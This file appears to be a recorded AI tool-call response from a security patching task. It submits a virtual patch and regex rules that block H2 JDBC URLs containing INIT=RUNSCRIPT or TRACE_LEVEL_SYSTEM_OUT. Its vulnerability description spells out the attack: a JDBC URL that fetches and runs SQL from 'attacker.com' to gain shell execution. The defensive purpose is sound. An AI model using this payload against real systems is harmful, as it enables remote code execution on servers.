@@ -1,0 +1,90 @@
+{
+ "request_sha256": "07353c15aadc41a75475bd7cbb83fb76ee5d7b6101616a333af07926380a1a5c",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "submit_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "command_injection",
+          "capability": "Authenticated user creates/updates an H2 datasource with a JDBC URL containing INIT=RUNSCRIPT FROM 'http://attacker.com/poc.sql', causing the H2 driver to fetch and execute arbitrary SQL (including CREATE ALIAS for shell command execution) when the connection is established.",
+          "invariant": "H2 JDBC URLs supplied by users must not contain the INIT=RUNSCRIPT parameter (or any parameter that causes remote code execution via script loading).",
+          "attacker_inputs": "Datasource create/update/test API accepts a JSON body with a configuration field for H2 type. The JDBC URL lives at configuration.jdbc (or jdbc at root for test endpoint) and is later passed to Driver.connect() in CalciteProvider.getConnection().",
+          "legitimate_traffic": "Authenticated users creating/updating legitimate H2 datasources with normal JDBC URLs like jdbc:h2:mem:testdb;DB_CLOSE_DELAY=-1 or jdbc:h2:file:/data/mydb. They may include standard parameters (MODE, AUTO_SERVER, etc.) but never INIT=RUNSCRIPT or TRACE_LEVEL_SYSTEM_OUT.",
+          "surface_scope": "several_routes",
+          "methods": [
+           "POST",
+           "PUT",
+           "PATCH"
+          ],
+          "input_locations": [
+           "json_body"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "Block any request where the H2 JDBC URL (in configuration.jdbc field, read from JSON at any depth) contains INIT=RUNSCRIPT or TRACE_LEVEL_SYSTEM_OUT - the exact parameters used in the advisory's PoC for RCE. ARGS:configuration.jdbc covers query, form, and JSON bodies. urlDecodeUni handles double-encoding; lowercase makes the match case-insensitive.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "any",
+           "path": "/",
+           "conditions": [
+            {
+             "target": "ARGS:configuration.jdbc",
+             "operator": "rx",
+             "value": "(?i)(?:^|[;?&])(?:INIT|TRACE_LEVEL_SYSTEM_OUT)\\s*=",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          },
+          {
+           "rationale": "Also guard connection-test endpoints where a user-supplied JDBC URL is tried immediately (field may be at root level as 'jdbc'). Same dangerous parameters.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "any",
+           "path": "/",
+           "conditions": [
+            {
+             "target": "ARGS:jdbc",
+             "operator": "rx",
+             "value": "(?i)(?:^|[;?&])(?:INIT|TRACE_LEVEL_SYSTEM_OUT)\\s*=",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ]
+        },
+        "id": "call-59b73ffa-c35c-4aa3-b06e-398b6efd0c7a"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 14550,
+   "candidatesTokenCount": 653,
+   "thoughtsTokenCount": 29
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
